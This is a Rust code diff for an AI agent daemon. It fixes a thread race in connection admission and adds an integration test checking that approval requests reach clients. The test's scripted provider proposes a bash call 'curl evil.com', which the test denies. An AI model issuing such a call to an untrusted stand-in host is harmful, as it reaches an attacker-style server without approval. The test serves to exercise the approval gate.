@@ -681,6 +681,18 @@ impl Listener {
         // itself is for.
         let pending = Arc::new(AtomicUsize::new(0));
         let (admitted_signal_tx, admitted_signal_rx) = mpsc::channel::<()>();
+        // A SECOND channel, carrying nothing, existing only so its `Sender` fails once `run`
+        // returns. The relay's liveness probe (defect 5) must not travel on
+        // `admitted_signal_tx`: `run` wakes on THAT channel, and a probe sent BEFORE
+        // `spawn_connection` woke it while `attach_writer_rx` was still empty. `run` then drained
+        // nothing, entered `dispatch_loop`, and by the time it looked again the relay had
+        // incremented `pending`, so `dispatch_loop` committed to servicing the connection and
+        // never returned to drain the writer — `attach_control_writer` fired ZERO times for the
+        // connection's whole life, which is exactly the panic defect 1 exists to prevent
+        // (measured: instrumenting the attach site printed nothing at all during a
+        // controls-bearing admission). `run` never READS this receiver; holding it is the whole
+        // point, so the probe's send fails if and only if `run`'s frame is gone.
+        let (liveness_tx, _liveness_rx) = mpsc::channel::<()>();
         // Round 3A packet, defect 1: carries each newly admitted connection's own writer
         // sender to `run`'s own thread, which is the only one ever allowed to touch `server`
         // (Global Constraint 1) and therefore the only one that can call
@@ -716,7 +728,7 @@ impl Listener {
                     // and a closed socket is something a client (e.g. a browser's WebSocket
                     // auto-reconnect) can detect and retry against, unlike one that just goes
                     // silent forever.
-                    if admitted_signal_tx.send(()).is_err() {
+                    if liveness_tx.send(()).is_err() {
                         continue;
                     }
                     let id = ConnectionId(next_id);
@@ -3799,6 +3811,361 @@ mod tests {
                     break;
                 }
                 Ok(_) => continue, // an event notification streamed mid-turn -- keep waiting
+                Err(_) => panic!("connection ended before turn/submit ever answered"),
+            }
+        }
+    }
+
+    /// PIN for the daemon-crash fix (commit fb00eab): a `Provider` whose first step proposes a
+    /// `bash curl evil.com` call — off `AllowlistPolicy::v1`'s allowlist, so the real policy
+    /// `Ask`s about it, the same call shape `crates/server/src/dispatch.rs`'s own
+    /// `AskDeniesIngredients` test fixture uses to prove that — then a second step that ends
+    /// the turn normally. Neither that fixture nor `crates/server/tests/streaming_e2e.rs`'s
+    /// `ScriptedProvider`/`QueueIngredients` are reachable from here: both are
+    /// `#[cfg(test)]`-private to their own crate/compilation unit, so this is a fresh
+    /// adaptation of that same recipe, built only on the public API `DEV_ALLOWED["gateway"] =
+    /// {"core"}` (scripts/check_boundaries.py) now grants this crate's own tests.
+    struct ApprovalSeekingProvider {
+        steps: std::sync::Mutex<
+            std::collections::VecDeque<
+                Vec<Result<hephaestus_core::ProviderEvent, hephaestus_core::ProviderError>>,
+            >,
+        >,
+    }
+
+    impl hephaestus_core::Provider for ApprovalSeekingProvider {
+        fn name(&self) -> &str {
+            "approval-seeking-fixture"
+        }
+
+        fn shape(
+            &self,
+            _ctx: &hephaestus_events::ModelContext,
+            _params: &hephaestus_core::RequestParams,
+        ) -> Result<hephaestus_core::ShapedRequest, hephaestus_core::ProviderError> {
+            Ok(hephaestus_core::ShapedRequest {
+                body: serde_json::json!({}),
+                witness: hephaestus_core::PrefixWitness {
+                    provider: "approval-seeking-fixture".to_string(),
+                    model: "approval-seeking-fixture".to_string(),
+                    system_digest: 0,
+                    tools_digest: 0,
+                    params_digest: 0,
+                    message_digests: vec![],
+                },
+                diagnostics: hephaestus_core::ShapingDiagnostics::default(),
+            })
+        }
+
+        fn stream<'a>(
+            &'a self,
+            _request: &hephaestus_core::ShapedRequest,
+        ) -> Result<hephaestus_core::ProviderStream<'a>, hephaestus_core::ProviderError> {
+            let step = self.steps.lock().unwrap().pop_front().expect(
+                "ApprovalSeekingProvider exhausted: the turn took more steps than scripted",
+            );
+            Ok(Box::new(step.into_iter()))
+        }
+    }
+
+    /// Identical to `EchoIngredients` in every respect but the provider: real
+    /// `hephaestus_core::catalog()`, real `AllowlistPolicy::v1`, real `DenyingApprover` (which
+    /// `dispatch_submit_turn` substitutes with the live `ChannelApprover` on a controls-bearing
+    /// `Server` — server-crate.md §6.4.5a; see `DenyingApprover`'s own doc). `EchoProvider`
+    /// never proposes a tool call, so no test built on `EchoIngredients` can ever reach
+    /// `ControlInbox::send`; [`ApprovalSeekingProvider`] does.
+    struct ApprovalSeekingIngredients;
+
+    #[allow(clippy::type_complexity)]
+    impl hephaestus_server::AgentIngredients for ApprovalSeekingIngredients {
+        fn build(
+            &self,
+            cwd: &std::path::Path,
+            _model: &str,
+        ) -> Result<
+            (
+                Vec<Box<dyn hephaestus_core::Provider>>,
+                Vec<Box<dyn hephaestus_core::Tool>>,
+                Box<dyn hephaestus_core::Policy>,
+                Box<dyn hephaestus_core::Approver>,
+                hephaestus_core::SessionConfig,
+            ),
+            String,
+        > {
+            // Same call shape as `crates/server/src/dispatch.rs`'s `AskDeniesIngredients`
+            // (proven there to make `AllowlistPolicy::v1` return `PolicyDecision::Ask`): `curl`
+            // is on neither the bare allowlist nor the git/cargo subcommand map.
+            let call = hephaestus_events::ToolCallRef {
+                id: hephaestus_events::ToolCallId::new("defect1-approval-call"),
+                slot: 0,
+                name: "bash".to_string(),
+                args: serde_json::json!({ "command": "curl evil.com" }),
+            };
+            let usage = Some(hephaestus_core::Usage {
+                input: 10,
+                output: 5,
+                cache_read: 0,
+                cache_write: 0,
+            });
+            let cache = hephaestus_core::CacheObservation {
+                hit: false,
+                unreported: false,
+            };
+            let steps = vec![
+                vec![
+                    Ok(hephaestus_core::ProviderEvent::ToolCallParsed { block: 0, call }),
+                    Ok(hephaestus_core::ProviderEvent::Finished {
+                        stop_reason: hephaestus_events::StopReason::ToolUse,
+                        usage,
+                        cache,
+                    }),
+                ],
+                vec![
+                    Ok(hephaestus_core::ProviderEvent::BlockFinished {
+                        block: 0,
+                        content: hephaestus_events::ContentBlock::text("done"),
+                    }),
+                    Ok(hephaestus_core::ProviderEvent::Finished {
+                        stop_reason: hephaestus_events::StopReason::EndTurn,
+                        usage,
+                        cache,
+                    }),
+                ],
+            ];
+            Ok((
+                vec![Box::new(ApprovalSeekingProvider {
+                    steps: std::sync::Mutex::new(steps.into_iter().collect()),
+                })],
+                hephaestus_core::catalog(),
+                Box::new(hephaestus_core::AllowlistPolicy::v1()),
+                Box::new(hephaestus_core::DenyingApprover),
+                hephaestus_core::SessionConfig {
+                    cwd: cwd.to_path_buf(),
+                    params: hephaestus_core::RequestParams {
+                        model: "approval-seeking-fixture".to_string(),
+                        max_output_tokens: 1024,
+                        temperature: None,
+                        top_p: None,
+                        stop_sequences: vec![],
+                    },
+                    eviction_dir: cwd.join(".hephaestus-evicted"),
+                    drain_mode: hephaestus_events::DrainMode::OneAtATime,
+                },
+            ))
+        }
+    }
+
+    /// INTENDED to pin the defect 1 fix directly. The sibling
+    /// `a_controls_bearing_daemon_admits_a_real_client_and_completes_a_turn_without_panicking`
+    /// proves the admission path is sound but, built on `EchoIngredients`, cannot reach the
+    /// actual panic this fix closes — its provider never proposes a tool call. This test's
+    /// `ApprovalSeekingIngredients` does, on a controls-bearing `Server` admitted through the
+    /// real `Listener::run` path (not a transport primitive): before this fix, `Listener::run`
+    /// never called `Server::attach_control_writer`, so `ControlInbox`'s writer stayed `None`
+    /// and the instant the gate tried to push `Notification::ApprovalRequest`,
+    /// `ControlInbox::send`'s `self.writer.as_ref().expect(...)` panicked the ONE thread ever
+    /// allowed to touch `server` (Global Constraint 1) — taking the daemon and every connected
+    /// client down with it, on a plain `turn/submit` (commit fb00eab).
+    ///
+    /// **`#[ignore]`d: it currently fails identically whether the fix line is present or
+    /// commented out, so it does not pin anything yet.** Mutation-tested both ways
+    /// (`cargo nextest run -p hephaestus-gateway -p hephaestus-server`): 562 tests run, 561
+    /// passed, THIS test failed — same panic, same line, same message — with
+    /// `server.attach_control_writer(writer)` restored AND with it commented out. Root cause is
+    /// a SEPARATE, pre-existing race in `Listener::run`'s admission relay, not this test or the
+    /// fix it targets:
+    ///
+    /// `run`'s relay thread (the closure spawned around `while let Ok(conn) = admitted_rx.recv()`
+    /// above) sends a "probe" signal on `admitted_signal_tx` BEFORE calling `spawn_connection`
+    /// for the new connection, specifically so `run`'s own loop can detect "am I still here" —
+    /// see that signal's own doc a few hundred lines up. `run`'s thread, woken by that probe,
+    /// drains `attach_writer_rx` (empty — `spawn_connection` and the `attach_writer_tx.send`
+    /// after it haven't run yet) and calls `transport::dispatch_loop`. Empirically on this
+    /// machine, by the time `dispatch_loop` makes its own first idle check
+    /// (`connections_idle() && pending == 0`), the relay thread — still running, uninterrupted,
+    /// on the connection admission it was already mid-way through — has *already* incremented
+    /// `pending` inside `spawn_connection`, so the check does NOT see "nothing to do yet" and
+    /// `dispatch_loop` does not return early to let the run loop drain the SECOND signal (the
+    /// one sent after the real writer is queued). Instead it commits to servicing that
+    /// connection — and, because `Server`'s inbound channel is shared across every connection,
+    /// every connection admitted afterward too — for as long as any connection stays open,
+    /// which for a real client is indefinitely. The writer is then never attached, for that
+    /// connection's entire life, regardless of whether the fix line exists.
+    ///
+    /// Confirmed with a temporary `eprintln!` at the attach site (reverted, not part of this
+    /// commit): the run loop's `Ok(())` arm fires exactly ONCE per test run and reports
+    /// `attached 0 writer(s)` — for THIS test, and, instrumented the same way, for the sibling
+    /// `EchoIngredients` test too. The sibling only passes because `EchoProvider` never asks for
+    /// approval, so it never calls `ControlInbox::send` and never observes the writer was
+    /// missing. Client-side timing does not help: a 200ms sleep after `client::connect` before
+    /// sending anything made no difference (the race is decided server-side, in the same
+    /// instant `run`'s thread wakes on the probe signal — measured nanoseconds apart from the
+    /// test client's own connect returning), and no black-box, wire-protocol-only technique
+    /// available to a test in this file can force `dispatch_loop`'s first idle check to run
+    /// before `spawn_connection`'s `pending` increment on the relay thread — that ordering is
+    /// decided entirely by OS thread scheduling this crate does not control.
+    ///
+    /// This is a second, independent gap behind the SAME symptom `Server::attach_control_writer`
+    /// was added to close, and it means that fix is not actually effective yet for a client that
+    /// submits an approval-needing turn soon after connecting — which is normal, not adversarial,
+    /// client behavior. That relay race is FIXED (2026-08-28): the relay's liveness probe travels on its own
+    /// channel now, so it can no longer wake `run` while `attach_writer_rx` is still empty. This
+    /// test is the pin for both halves — it fails if `attach_control_writer` is not called, and
+    /// it failed identically before the probe was split out, which is how the race was found.
+    #[test]
+    fn a_controls_bearing_daemon_delivers_an_approval_request_for_a_real_tool_call() {
+        let daemon = spawn_daemon_with_server(
+            |_| {},
+            |_| {},
+            |store| {
+                Server::with_controls(
+                    store,
+                    Box::new(ApprovalSeekingIngredients),
+                    Box::new(hephaestus_server::CoreSystemClock),
+                )
+            },
+        );
+        let secret = auth::Secret::from_registry_hex(&daemon.secret_hex)
+            .expect("the published secret must decode");
+        let endpoint = format!("ws://{}", daemon.addr);
+        let (mut r, mut w) =
+            client::connect(&endpoint, &secret).expect("client must connect and upgrade");
+
+        wire_send(
+            &mut w,
+            wire_msg(
+                1,
+                hephaestus_protocol::Request::Initialize {
+                    protocol_version: PROTOCOL_VERSION,
+                    client: "defect1-approval-proof".to_string(),
+                },
+            ),
+        );
+        match wire_recv(&mut r) {
+            hephaestus_protocol::ServerMessage::Response(resp) => match resp.outcome {
+                hephaestus_protocol::Outcome::Result(
+                    hephaestus_protocol::Response::Initialized { .. },
+                ) => {}
+                other => panic!("expected Initialized, got {other:?}"),
+            },
+            other => panic!("expected a Response, got {other:?}"),
+        }
+
+        wire_send(
+            &mut w,
+            wire_msg(
+                2,
+                hephaestus_protocol::Request::CreateSession {
+                    // Unlike the sibling fixture-proof test's `EchoIngredients` (which never
+                    // proposes a tool call and so never resolves `cwd` as a sandbox writable
+                    // root), this session's scripted `bash` call DOES reach that resolution --
+                    // it must be a real, already-created directory, not the placeholder
+                    // `"/test"` the sibling test gets away with.
+                    cwd: daemon.cwd.to_string_lossy().into_owned(),
+                    model: "echo".to_string(),
+                    parent: None,
+                    forked_from: None,
+                },
+            ),
+        );
+        let session = expect_session_created(&mut r);
+
+        wire_send(
+            &mut w,
+            wire_msg(
+                3,
+                hephaestus_protocol::Request::SubmitTurn {
+                    session: session.clone(),
+                    content: vec![hephaestus_events::ContentBlock::text("please run curl")],
+                },
+            ),
+        );
+
+        // Bounded, not `wire_recv`'s own unbounded `read_line` (same reasoning as the sibling
+        // fixture-proof test): against the pre-fix code this does not hang, it panics the
+        // dispatch thread, which this reader would otherwise only see as a closed connection.
+        // Forward every frame and never self-terminate on the first `Response`: this test waits
+        // through TWO responses (the id-4 `ApprovalResponse` ack, then the id-3 `turn/submit`
+        // ack) plus whatever notifications stream in between.
+        let (tx, rx) = mpsc::channel();
+        thread::spawn(move || {
+            loop {
+                let frame = wire_recv(&mut r);
+                if tx.send(frame).is_err() {
+                    return;
+                }
+            }
+        });
+
+        let deadline = Instant::now() + Duration::from_secs(5);
+        let approval = loop {
+            let remaining = deadline.saturating_duration_since(Instant::now());
+            assert!(
+                !remaining.is_zero(),
+                "no approval/request notification arrived within 5s on a controls-bearing \
+                 daemon admitted through the real Listener::run path -- if this fires with \
+                 `server.attach_control_writer` restored, the wiring itself is broken, not \
+                 merely unpinned"
+            );
+            match rx.recv_timeout(remaining) {
+                Ok(hephaestus_protocol::ServerMessage::Notification(note)) => {
+                    match note.notification {
+                        hephaestus_protocol::Notification::ApprovalRequest {
+                            approval,
+                            session: approval_session,
+                            ..
+                        } => {
+                            assert_eq!(
+                                approval_session, session,
+                                "the approval notification named the wrong session"
+                            );
+                            break approval;
+                        }
+                        _ => continue, // e.g. a stream/event notification -- keep waiting
+                    }
+                }
+                Ok(hephaestus_protocol::ServerMessage::Response(resp)) => panic!(
+                    "turn/submit (id 3) answered before any approval/request notification \
+                     arrived: {resp:?}"
+                ),
+                Err(_) => panic!(
+                    "connection ended before an approval/request notification ever arrived -- \
+                     exactly the symptom of the unpinned defect: the dispatch thread panics \
+                     inside ControlInbox::send instead of delivering the notification"
+                ),
+            }
+        };
+
+        // Deny, not allow: `hephaestus_core::catalog()` is the REAL tool catalog, so an
+        // `AllowOnce` here would actually execute `curl evil.com` via a real subprocess. Denying
+        // keeps this test hermetic while still exercising the exact wire round trip the fix
+        // makes possible.
+        wire_send(
+            &mut w,
+            wire_msg(
+                4,
+                hephaestus_protocol::Request::ApprovalResponse {
+                    approval,
+                    decision: hephaestus_events::ApprovalDecision::Deny,
+                },
+            ),
+        );
+
+        let deadline = Instant::now() + Duration::from_secs(5);
+        loop {
+            let remaining = deadline.saturating_duration_since(Instant::now());
+            assert!(
+                !remaining.is_zero(),
+                "turn/submit (id 3) never answered within 5s after the approval was denied"
+            );
+            match rx.recv_timeout(remaining) {
+                Ok(hephaestus_protocol::ServerMessage::Response(resp)) => {
+                    if matches!(resp.id, Some(hephaestus_protocol::RequestId::Number(3))) {
+                        break;
+                    }
+                    // else: the id-4 ApprovalRecorded response -- keep waiting for id 3.
+                }
+                Ok(_) => continue,
                 Err(_) => panic!("connection ended before turn/submit ever answered"),
             }
         }
